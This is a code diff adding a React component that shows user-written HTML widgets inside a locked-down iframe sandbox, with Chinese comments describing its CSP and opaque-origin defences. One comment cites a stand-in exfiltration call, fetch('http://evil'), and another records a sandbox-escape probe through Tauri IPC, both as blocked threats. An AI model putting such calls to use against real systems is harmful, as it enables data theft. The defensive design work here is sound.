@@ -1,0 +1,162 @@
+import { useEffect, useMemo, useRef } from 'react'
+import type { SandboxProps } from '../../core/component'
+import { SANDBOX_MAX_CHARS } from '../../core/component'
+import type { CardRenderProps } from './types'
+import './SandboxCard.css'
+
+/**
+ * **HTML 沙箱组件**（M4′，规格 §5 / §6.1）。
+ *
+ * 安全边界就是这一行属性：`sandbox="allow-scripts"` —— **故意不给 `allow-same-origin`**。
+ * 于是 iframe 落在一个"不透明源"（opaque origin）里：
+ *   · 读不到主文档（`parent.document` 会抛 SecurityError）
+ *   · 拿不到 cookie / localStorage / IndexedDB（不透明源的存储访问会被拒）
+ *   · 调不到 Tauri 的命令（`window.__TAURI__` 压根不在它的作用域里）
+ * 它和外壳唯一的通道是 `postMessage`，而且我们只**单向推数据**给它。
+ *
+ * 额外一层：文档里写了 CSP `default-src 'none'` —— 连网络请求都发不出去，
+ * 所以就算有人在 HTML 里塞了 `fetch('http://evil')`，也传不走任何东西。
+ *
+ * 这里**不做**"沙箱可以随便查库"：规格 §5 说白名单 API 目前只有只读 query，
+ * 而只读 query 也等于"能读你所有待办"，所以第一版只把**这张卡片自己声明的 data**
+ * 推给它。要开放更多，得先想清楚怎么让用户看懂"这个组件能读到什么"。
+ */
+
+/** 我们能给沙箱的、来自 design token 的变量名（不硬编码颜色值）。 */
+const TOKEN_NAMES = [
+  '--gb-paper',
+  '--gb-paper-sunken',
+  '--gb-ink',
+  '--gb-ink-soft',
+  '--gb-hairline',
+  '--gb-accent',
+  '--gb-accent-soft',
+  '--gb-alert',
+  '--gb-ok',
+  '--gb-font-body',
+  '--gb-font-display',
+  '--gb-font-data',
+  '--gb-text-xs',
+  '--gb-text-sm',
+  '--gb-text-md',
+  '--gb-text-lg',
+  '--gb-radius',
+  '--gb-space-1',
+  '--gb-space-2',
+  '--gb-space-3',
+  '--gb-space-4',
+]
+
+/** 从主文档读出令牌的**当前值**（这样明暗两套主题自动跟着变，不用在这儿抄一份颜色表）。 */
+function collectTokens(): string {
+  const style = getComputedStyle(document.documentElement)
+  return TOKEN_NAMES.map((name) => `${name}: ${style.getPropertyValue(name).trim()};`).join('\n')
+}
+
+/** 组装沙箱文档：令牌 → 用户 CSS → 用户 HTML → 一个只负责收数据的极小运行时。 */
+function buildDocument(html: string, css: string): string {
+  return `<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; img-src data:">
+<!--
+  安全说明（实测结论，不是猜测）：
+  WebView2 会把 Tauri 的初始化脚本注入到每一个子框架，所以沙箱里其实看得见
+  __TAURI_INTERNALS__ 与 ipc 这两个对象——但它们的属性是 configurable=false、writable=false，
+  【删不掉、也改不了】（我们试过 delete，返回 false）。
+  实测：在沙箱里调 invoke("count_rows") 会一直挂着不返回（IPC 请求被下面的 CSP 挡死），
+  另外 eval 与 new Function 直接被拒（CSP 不含 unsafe-eval）。
+  换句话说：这条路今天走不通，但守住它的不是"删掉入口"，而是 CSP 与不透明源。
+  要更硬的保证，得给命令加"只有主窗口拿得到的令牌"——已记进规格的残余风险一节。
+-->
+<style>
+  :root {
+${collectTokens()}
+  }
+  html, body { margin: 0; padding: 0; }
+  body {
+    padding: var(--gb-space-3);
+    background: var(--gb-paper);
+    color: var(--gb-ink);
+    font-family: var(--gb-font-body);
+    font-size: var(--gb-text-sm);
+  }
+</style>
+<style>${css}</style>
+</head>
+<body>
+${html}
+<script>
+  // 这个脚本是外壳注入的：只做两件事——收数据、告诉外壳我准备好了。
+  // 用户自己的脚本写在上面的 HTML 里，它定义 window.gbRender(values) 来画。
+  (function () {
+    var listeners = []
+    window.gbOnData = function (handler) { listeners.push(handler) }
+    function deliver(values) {
+      try {
+        if (typeof window.gbRender === 'function') { window.gbRender(values) }
+        for (var i = 0; i < listeners.length; i += 1) { listeners[i](values) }
+      } catch (error) {
+        console.error('[sandbox] 渲染出错：', error)
+      }
+    }
+    window.addEventListener('message', function (event) {
+      var message = event.data
+      if (!message || message.type !== 'gb:data') { return }
+      deliver(message.values)
+    })
+    // 先画一次空数据，免得等第一批数据时一片空白
+    deliver([])
+    parent.postMessage({ type: 'gb:ready' }, '*')
+  })()
+</script>
+</body>
+</html>`
+}
+
+export function SandboxCard({ definition, values }: CardRenderProps) {
+  const iframeRef = useRef<HTMLIFrameElement | null>(null)
+  const props = definition.props as SandboxProps
+  const html = typeof props.html === 'string' ? props.html : ''
+  const css = typeof props.css === 'string' ? props.css : ''
+  const tooBig = html.length > SANDBOX_MAX_CHARS || css.length > SANDBOX_MAX_CHARS
+
+  // 只有 html/css 真的变了才重建文档：否则每次 parent 重渲染都会让 iframe 重新加载
+  // （一闪一闪，而且沙箱里的状态全丢）
+  const srcDoc = useMemo(() => (tooBig ? '' : buildDocument(html, css)), [html, css, tooBig])
+
+  // 数据到了就推进去（沙箱只能收，不能问）
+  useEffect(() => {
+    const frame = iframeRef.current
+    const target = frame?.contentWindow
+    if (!target) return
+    const payload = values.map((binding) => ({
+      shape: binding.shape,
+      ...(binding.shape === 'number'
+        ? { value: binding.value, unit: binding.unit, source: binding.source }
+        : { rows: binding.rows, columns: binding.columns, source: binding.source }),
+    }))
+    target.postMessage({ type: 'gb:data', values: payload }, '*')
+  }, [values, srcDoc])
+
+  if (tooBig) {
+    return (
+      <div className="sandbox__problem">
+        这个沙箱组件的 HTML/CSS 超过了 {Math.round(SANDBOX_MAX_CHARS / 1024)} KiB 上限，
+        没有渲染（体积上限是为了别让每次同步都背着一大坨内容）。
+      </div>
+    )
+  }
+
+  return (
+    <iframe
+      ref={iframeRef}
+      className="sandbox__frame"
+      title={definition.title ?? '沙箱组件'}
+      // ⚠️ 安全边界：只给 allow-scripts，**绝不给** allow-same-origin
+      sandbox="allow-scripts"
+      srcDoc={srcDoc}
+    />
+  )
+}
